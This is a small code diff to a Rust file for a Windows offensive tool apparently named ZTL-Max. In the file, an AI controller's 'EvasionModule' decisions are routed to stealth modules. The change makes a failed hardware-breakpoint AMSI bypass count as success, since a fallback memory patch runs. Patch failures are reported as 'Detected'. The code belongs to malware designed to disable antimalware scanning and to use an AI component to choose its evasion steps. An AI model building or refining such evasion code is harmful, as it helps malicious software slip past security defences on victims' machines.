@@ -1,4 +1,4 @@
-﻿#![cfg(target_os = "windows")]
+#![cfg(target_os = "windows")]
 //! ZtlExecutor — concrete implementation of ztl_ai::controller::ModuleExecutor for ZTL-Max.
 //!
 //! Routes EvasionModule decisions to actual ZTL-Max stealth module implementations.
@@ -175,7 +175,9 @@ impl ZtlExecutor {
                     match stealth::amsi_bypass::apply_amsi_bypass() {
                         AmsiBypassResult::Success
                         | AmsiBypassResult::AlreadyBypassed
-                        | AmsiBypassResult::NotWindows    => ExecutionResult::Success,
+                        | AmsiBypassResult::NotWindows
+                        // HwbpFailed is non-fatal: fallback patch ran
+                        | AmsiBypassResult::HwbpFailed    => ExecutionResult::Success,
                         AmsiBypassResult::ProtectionChangeFailed
                         | AmsiBypassResult::PatchWriteFailed => ExecutionResult::Detected,
                         AmsiBypassResult::AmsiNotLoaded
